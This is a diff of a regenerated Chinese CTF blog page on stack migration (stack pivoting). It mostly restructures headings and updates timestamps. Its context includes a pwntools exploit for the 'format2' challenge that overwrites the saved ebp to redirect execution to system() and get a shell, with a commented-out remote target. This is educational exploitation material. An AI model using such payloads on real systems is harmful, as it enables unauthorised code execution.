@@ -94,7 +94,7 @@
 <meta property="og:locale" content="zh_CN">
 <meta property="og:image" content="https://j1ya-22.github.io/images/redefine-og.webp">
 <meta property="article:published_time" content="2026-01-07T14:39:39.000Z">
-<meta property="article:modified_time" content="2026-12-18T13:52:16.200Z">
+<meta property="article:modified_time" content="2026-12-18T14:16:35.747Z">
 <meta property="article:author" content="j1ya">
 <meta property="article:tag" content="栈迁移">
 <meta name="twitter:card" content="summary">
@@ -532,8 +532,8 @@
     
         <span class="article-date article-meta-item">
             <i class="fa-regular fa-wrench"></i>&nbsp;
-            <span class="desktop">2026-12-18 21:52:16</span>
-            <span class="mobile">2026-12-18 21:52:16</span>
+            <span class="desktop">2026-12-18 22:16:35</span>
+            <span class="mobile">2026-12-18 22:16:35</span>
             <span class="hover-info">更新</span>
         </span>
     
@@ -612,7 +612,7 @@
                       class="" title="img"
                 >
 
-<h1 id="覆盖到rbp——任意地址写"><a href="#覆盖到rbp——任意地址写" class="headerlink" title="覆盖到rbp——任意地址写"></a>覆盖到rbp——任意地址写</h1><img  
+<h1 id="覆盖范围"><a href="#覆盖范围" class="headerlink" title="覆盖范围"></a>覆盖范围</h1><h2 id="覆盖到rbp"><a href="#覆盖到rbp" class="headerlink" title="覆盖到rbp"></a>覆盖到rbp</h2><img  
                      lazyload
                      src="/images/loading.svg"
                      data-src="/2026/01/07/%E6%A0%88%E8%BF%81%E7%A7%BB%E7%AE%80%E5%8D%95%E6%80%BB%E7%BB%93/1707835598173-9c42120d-998d-466f-8f4e-610bdcd2596e.png"
@@ -642,7 +642,7 @@
 
 
 
-<h2 id="攻防世界format2"><a href="#攻防世界format2" class="headerlink" title="攻防世界format2"></a>攻防世界format2</h2><img  
+<h3 id="攻防世界format2"><a href="#攻防世界format2" class="headerlink" title="攻防世界format2"></a>攻防世界format2</h3><img  
                      lazyload
                      src="/images/loading.svg"
                      data-src="/2026/01/07/%E6%A0%88%E8%BF%81%E7%A7%BB%E7%AE%80%E5%8D%95%E6%80%BB%E7%BB%93/1707919118979-9a28ed2f-59b8-47be-b846-3908a365e28d.png"
@@ -673,13 +673,13 @@
                       class="" title="img"
                 >
 
-<p>为了便于分析，input存入如下内容aaaabbbbcccc</p>
+<p>为方便分析，input存入如下内容aaaabbbbcccc</p>
 <p>那么auth依然正常退出到main，但是main的ebp变成了cccc,当main要退出时，执行leave指令mov esp,ebp</p>
 <p>esp变成了cccc,那么pop ebp就使得ebp &#x3D; [cccc],接下来,retn 即执行call [cccc+ 4]</p>
 <p>把bbbb改成system的地址,把cccc（父函数main的ebp）改成input_addr，那么就能getshell</p>
 <div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> base64</span><br><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"><span class="comment">#p=remote(&#x27;61.147.171.105&#x27;,55599)</span></span><br><span class="line"><span class="comment">#p=process(&quot;./9eb304f8cf4641339ef4fd4b0f204b86&quot;)</span></span><br><span class="line">p=gdb.debug(<span class="string">&#x27;./9eb304f8cf4641339ef4fd4b0f204b86&#x27;</span>)</span><br><span class="line">sys_addr=<span class="number">0x08049284</span>	</span><br><span class="line">input_addr=<span class="number">0x0811EB40</span></span><br><span class="line">payload=<span class="string">b&#x27;aaaa&#x27;</span>+p32(sys_addr)+p32(input_addr)</span><br><span class="line">p.sendline(base64.b64encode(payload))</span><br><span class="line">p.interactive()</span><br></pre></td></tr></table></figure></div>
 
-<h1 id="覆盖到返回地址——增加栈迁移长度"><a href="#覆盖到返回地址——增加栈迁移长度" class="headerlink" title="覆盖到返回地址——增加栈迁移长度"></a>覆盖到返回地址——增加栈迁移长度</h1><h2 id="泄露栈空间"><a href="#泄露栈空间" class="headerlink" title="泄露栈空间"></a>泄露栈空间</h2><p>直接打印栈地址</p>
+<h2 id="覆盖到返回地址"><a href="#覆盖到返回地址" class="headerlink" title="覆盖到返回地址"></a>覆盖到返回地址</h2><h3 id="泄露栈空间"><a href="#泄露栈空间" class="headerlink" title="泄露栈空间"></a>泄露栈空间</h3><p>直接打印栈地址</p>
 <img  
                      lazyload
                      src="/images/loading.svg"
@@ -738,7 +738,7 @@
 
 
 
-<h2 id="不泄露栈空间"><a href="#不泄露栈空间" class="headerlink" title="不泄露栈空间"></a>不泄露栈空间</h2><p>前提：未开PIE保护</p>
+<h3 id="不泄露栈空间"><a href="#不泄露栈空间" class="headerlink" title="不泄露栈空间"></a>不泄露栈空间</h3><p>前提：未开PIE保护</p>
 <p>要迁移到bss段上，需要通过第二次read往bss段上写system相关的内容，下面read长度应该是0x60</p>
 <img  
                      lazyload
@@ -780,7 +780,8 @@
 
 
 
-<h2 id="————下面以三种不同迁移情况为例进一步介绍————"><a href="#————下面以三种不同迁移情况为例进一步介绍————" class="headerlink" title="————下面以三种不同迁移情况为例进一步介绍————"></a>————下面以三种不同迁移情况为例进一步介绍————</h2><h1 id="迁移到栈"><a href="#迁移到栈" class="headerlink" title="迁移到栈"></a>迁移到栈</h1><p>必然要泄露栈相关地址才能迁移到栈</p>
+<p>————下面以三种不同迁移情况为例进一步介绍————</p>
+<h1 id="迁移到栈"><a href="#迁移到栈" class="headerlink" title="迁移到栈"></a>迁移到栈</h1><p>必然要泄露栈相关地址才能迁移到栈</p>
 <h2 id="NewStarCTF2023-stack-migration"><a href="#NewStarCTF2023-stack-migration" class="headerlink" title="NewStarCTF2023-stack_migration"></a>NewStarCTF2023-stack_migration</h2><p>有了栈地址，直接迁移到栈上</p>
 <img  
                      lazyload
@@ -1095,7 +1096,7 @@
         
             <li>
                 <strong>更新于
-                    :</strong> 2026-12-18 21:52:16
+                    :</strong> 2026-12-18 22:16:35
             </li>
         
         <li>
@@ -1232,7 +1233,7 @@
 	<div class="post-toc">
 		<div class="toc-title">目录</div>
 		<div class="page-title">栈迁移简单总结</div>
-		<ol class="nav"><li class="nav-item nav-level-1"><a class="nav-link" href="#%E7%AE%80%E4%BB%8B"><span class="nav-text">简介</span></a></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E8%A6%86%E7%9B%96%E5%88%B0rbp%E2%80%94%E2%80%94%E4%BB%BB%E6%84%8F%E5%9C%B0%E5%9D%80%E5%86%99"><span class="nav-text">覆盖到rbp——任意地址写</span></a><ol class="nav-child"><li class="nav-item nav-level-2"><a class="nav-link" href="#%E6%94%BB%E9%98%B2%E4%B8%96%E7%95%8Cformat2"><span class="nav-text">攻防世界format2</span></a></li></ol></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E8%A6%86%E7%9B%96%E5%88%B0%E8%BF%94%E5%9B%9E%E5%9C%B0%E5%9D%80%E2%80%94%E2%80%94%E5%A2%9E%E5%8A%A0%E6%A0%88%E8%BF%81%E7%A7%BB%E9%95%BF%E5%BA%A6"><span class="nav-text">覆盖到返回地址——增加栈迁移长度</span></a><ol class="nav-child"><li class="nav-item nav-level-2"><a class="nav-link" href="#%E6%B3%84%E9%9C%B2%E6%A0%88%E7%A9%BA%E9%97%B4"><span class="nav-text">泄露栈空间</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E4%B8%8D%E6%B3%84%E9%9C%B2%E6%A0%88%E7%A9%BA%E9%97%B4"><span class="nav-text">不泄露栈空间</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E2%80%94%E2%80%94%E2%80%94%E2%80%94%E4%B8%8B%E9%9D%A2%E4%BB%A5%E4%B8%89%E7%A7%8D%E4%B8%8D%E5%90%8C%E8%BF%81%E7%A7%BB%E6%83%85%E5%86%B5%E4%B8%BA%E4%BE%8B%E8%BF%9B%E4%B8%80%E6%AD%A5%E4%BB%8B%E7%BB%8D%E2%80%94%E2%80%94%E2%80%94%E2%80%94"><span class="nav-text">————下面以三种不同迁移情况为例进一步介绍————</span></a></li></ol></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E8%BF%81%E7%A7%BB%E5%88%B0%E6%A0%88"><span class="nav-text">迁移到栈</span></a><ol class="nav-child"><li class="nav-item nav-level-2"><a class="nav-link" href="#NewStarCTF2023-stack-migration"><span class="nav-text">NewStarCTF2023-stack_migration</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#ciscn-2019-es-2"><span class="nav-text">ciscn_2019_es_2</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#2024basectf-stack-in-stack"><span class="nav-text">2024basectf-stack_in_stack</span></a></li></ol></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E8%BF%81%E7%A7%BB%E5%88%B0bss%E6%AE%B5"><span class="nav-text">迁移到bss段</span></a><ol class="nav-child"><li class="nav-item nav-level-2"><a class="nav-link" href="#HITCON-Training-master-lab6-migration"><span class="nav-text">HITCON-Training-master lab6-migration</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#2024%E7%BE%8A%E5%9F%8E%E6%9D%AF-pstack"><span class="nav-text">2024羊城杯-pstack</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#2023HGAMEweek1-orw"><span class="nav-text">2023HGAMEweek1-orw</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#2020gyctf-borrowstack"><span class="nav-text">2020gyctf-borrowstack</span></a></li></ol></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E8%BF%81%E7%A7%BB%E5%88%B0%E9%9A%8F%E6%9C%BA%E5%9C%B0%E5%9D%80"><span class="nav-text">迁移到随机地址</span></a><ol class="nav-child"><li class="nav-item nav-level-2"><a class="nav-link" href="#2024HGAMEweek1-ezfmt"><span class="nav-text">2024HGAMEweek1-ezfmt</span></a></li></ol></li></ol>
+		<ol class="nav"><li class="nav-item nav-level-1"><a class="nav-link" href="#%E7%AE%80%E4%BB%8B"><span class="nav-text">简介</span></a></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E8%A6%86%E7%9B%96%E8%8C%83%E5%9B%B4"><span class="nav-text">覆盖范围</span></a><ol class="nav-child"><li class="nav-item nav-level-2"><a class="nav-link" href="#%E8%A6%86%E7%9B%96%E5%88%B0rbp"><span class="nav-text">覆盖到rbp</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#%E6%94%BB%E9%98%B2%E4%B8%96%E7%95%8Cformat2"><span class="nav-text">攻防世界format2</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E8%A6%86%E7%9B%96%E5%88%B0%E8%BF%94%E5%9B%9E%E5%9C%B0%E5%9D%80"><span class="nav-text">覆盖到返回地址</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#%E6%B3%84%E9%9C%B2%E6%A0%88%E7%A9%BA%E9%97%B4"><span class="nav-text">泄露栈空间</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E4%B8%8D%E6%B3%84%E9%9C%B2%E6%A0%88%E7%A9%BA%E9%97%B4"><span class="nav-text">不泄露栈空间</span></a></li></ol></li></ol></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E8%BF%81%E7%A7%BB%E5%88%B0%E6%A0%88"><span class="nav-text">迁移到栈</span></a><ol class="nav-child"><li class="nav-item nav-level-2"><a class="nav-link" href="#NewStarCTF2023-stack-migration"><span class="nav-text">NewStarCTF2023-stack_migration</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#ciscn-2019-es-2"><span class="nav-text">ciscn_2019_es_2</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#2024basectf-stack-in-stack"><span class="nav-text">2024basectf-stack_in_stack</span></a></li></ol></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E8%BF%81%E7%A7%BB%E5%88%B0bss%E6%AE%B5"><span class="nav-text">迁移到bss段</span></a><ol class="nav-child"><li class="nav-item nav-level-2"><a class="nav-link" href="#HITCON-Training-master-lab6-migration"><span class="nav-text">HITCON-Training-master lab6-migration</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#2024%E7%BE%8A%E5%9F%8E%E6%9D%AF-pstack"><span class="nav-text">2024羊城杯-pstack</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#2023HGAMEweek1-orw"><span class="nav-text">2023HGAMEweek1-orw</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#2020gyctf-borrowstack"><span class="nav-text">2020gyctf-borrowstack</span></a></li></ol></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E8%BF%81%E7%A7%BB%E5%88%B0%E9%9A%8F%E6%9C%BA%E5%9C%B0%E5%9D%80"><span class="nav-text">迁移到随机地址</span></a><ol class="nav-child"><li class="nav-item nav-level-2"><a class="nav-link" href="#2024HGAMEweek1-ezfmt"><span class="nav-text">2024HGAMEweek1-ezfmt</span></a></li></ol></li></ol>
 
 	</div>
 </div>
